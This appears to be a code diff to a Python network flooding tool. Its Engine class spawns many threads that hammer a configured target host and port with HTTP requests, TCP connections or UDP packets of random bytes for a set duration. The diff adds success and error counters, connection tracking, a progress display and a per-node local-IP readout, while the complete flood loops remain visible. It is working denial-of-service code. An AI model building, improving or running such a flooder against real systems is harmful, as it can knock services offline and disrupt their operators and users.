@@ -142,7 +142,20 @@ def screen(title):
     print()
 
 
+def local_ip():
+    s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    try:
+        s.connect(("8.8.8.8", 80))
+        return s.getsockname()[0]
+    except Exception:
+        return "?"
+    finally:
+        s.close()
+
+
 class Engine:
+    LINES = 5
+
     def __init__(self, cfg, emit):
         self.cfg = cfg
         self.emit = emit
@@ -150,39 +163,71 @@ class Engine:
         self.lock = threading.Lock()
         self.hits = 0
         self.byts = 0
+        self.ok = 0
+        self.err = 0
+        self.active = 0
         self.pps = 0
         self.bw = 0
         self.drawn = False
         self.t0 = time.time()
+        self.local = local_ip()
         self.host = cfg["host"]
         self.ip = cfg["ip"]
         self.port = int(cfg["port"])
         self.path = cfg.get("path") or "/"
         self.mode = cfg.get("mode", "http")
         self.tls = bool(cfg.get("tls"))
+        self.dur = int(cfg.get("duration") or 0)
         self.ctx = ssl._create_unverified_context() if self.tls else None
         self.pay = os.urandom(1024)
 
-    def _add(self, h, b):
+    def _ok(self, n):
         with self.lock:
-            self.hits += h
-            self.byts += b
+            self.hits += 1
+            self.byts += n
+            self.ok += 1
+
+    def _fail(self):
+        with self.lock:
+            self.hits += 1
+            self.err += 1
+
+    def _open(self):
+        with self.lock:
+            self.active += 1
+
+    def _close(self):
+        with self.lock:
+            self.active -= 1
 
     def _draw(self, el):
+        with self.lock:
+            ok, err, active, hits, byts = self.ok, self.err, self.active, self.hits, self.byts
+        tot = ok + err
+        rate = (ok * 100 // tot) if tot else 100
+        pct = min(100, int(el * 100 / self.dur)) if self.dur else 0
+        width = max(10, min(30, shutil.get_terminal_size((60, 20)).columns - 26))
+        bar = "█" * int(width * pct / 100) + "░" * (width - int(width * pct / 100))
         lines = [
             f" {R}target{RST}  {W}{self.host}{RST} {DIM}→{RST} {W}{self.ip}:{self.port}{RST} "
             f"{DIM}·{RST} {W}{self.mode}{RST} {DIM}·{RST} {W}{self.cfg.get('threads')} thr{RST}",
-            f" {R}{el:>4}s{RST} {DIM}│{RST} {W}{human(self.pps)} req/s{RST} "
-            f"{DIM}·{RST} {W}{human(self.bw)}B/s{RST} {DIM}·{RST} {W}{self.hits} hits{RST}",
+            f" {R}node{RST}    {W}{self.local}{RST} {DIM}·{RST} {W}{el}s{RST} "
+            f"{DIM}·{RST} {W}{max(0, self.dur - el)}s left{RST}",
+            f" {R}{el:>4}s{RST} {DIM}│{RST} {R}{bar}{RST} {W}{pct}%{RST}",
+            f" {W}{human(self.pps)} req/s{RST} {DIM}·{RST} {W}{human(self.bw)}B/s{RST} "
+            f"{DIM}·{RST} {W}{human(hits)} hits{RST} {DIM}·{RST} {W}{human(byts)}B{RST}",
+            f" {W}{active} conns{RST} {DIM}·{RST} {W}{err} err{RST} {DIM}·{RST} {W}{rate}% ok{RST}",
         ]
         if self.drawn:
-            print(f"\033[{len(lines)}A", end="")
+            print(f"\033[{self.LINES}A", end="")
         for l in lines:
             print("\r\033[K" + l, flush=True)
         self.drawn = True
 
     def _http(self):
         while not self.stop_ev.is_set():
+            s = None
+            self._open()
             try:
                 s = socket.socket()
                 s.settimeout(4)
@@ -198,33 +243,55 @@ class Engine:
                     s.recv(2048)
                 except Exception:
                     pass
-                self._add(1, len(req))
-                s.close()
+                self._ok(len(req))
             except Exception:
-                self._add(1, 0)
+                self._fail()
+            finally:
+                self._close()
+                if s:
+                    try:
+                        s.close()
+                    except Exception:
+                        pass
 
     def _tcp(self):
         while not self.stop_ev.is_set():
+            s = None
+            self._open()
             try:
                 s = socket.socket()
                 s.settimeout(4)
                 s.connect((self.ip, self.port))
                 s.sendall(self.pay)
-                self._add(1, len(self.pay))
-                s.close()
+                self._ok(len(self.pay))
             except Exception:
-                self._add(1, 0)
+                self._fail()
+            finally:
+                self._close()
+                if s:
+                    try:
+                        s.close()
+                    except Exception:
+                        pass
 
     def _udp(self):
         while not self.stop_ev.is_set():
+            s = None
+            self._open()
             try:
                 s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
                 s.settimeout(2)
                 s.sendto(self.pay, (self.ip, self.port))
-                self._add(1, len(self.pay))
-                s.close()
+                self._ok(len(self.pay))
             except Exception:
-                self._add(1, 0)
+                self._fail()
+            finally:
+                self._close()
+                if s:
+                    try:
+                        s.close()
+                    except Exception:
+                        pass
 
     def _reporter(self):
         lh = lb = 0
@@ -240,7 +307,7 @@ class Engine:
                 self._draw(int(time.time() - self.t0))
 
     def _watchdog(self):
-        time.sleep(int(self.cfg.get("duration", 60)))
+        time.sleep(self.dur)
         self.stop()
 
     def start(self):
@@ -248,7 +315,7 @@ class Engine:
         for _ in range(int(self.cfg.get("threads", 64))):
             threading.Thread(target=fn, daemon=True).start()
         threading.Thread(target=self._reporter, daemon=True).start()
-        if self.cfg.get("duration"):
+        if self.dur:
             threading.Thread(target=self._watchdog, daemon=True).start()
 
     def stop(self):
@@ -256,10 +323,14 @@ class Engine:
             return
         self.stop_ev.set()
         with self.lock:
-            h, b = self.hits, self.byts
-        time.sleep(0.15)
-        print()
-        log("done", f"{h} hits · {b/1048576:.1f} MB", W)
+            h, b, ok, err = self.hits, self.byts, self.ok, self.err
+        time.sleep(0.25)
+        if self.drawn:
+            print(f"\033[{self.LINES}A", end="")
+            for _ in range(self.LINES):
+                print("\r\033[K")
+            print(f"\033[{self.LINES}A", end="")
+        log("done", f"{h} hits · {b/1048576:.1f} MB · {ok} ok · {err} err", W)
 
 
 async def main():
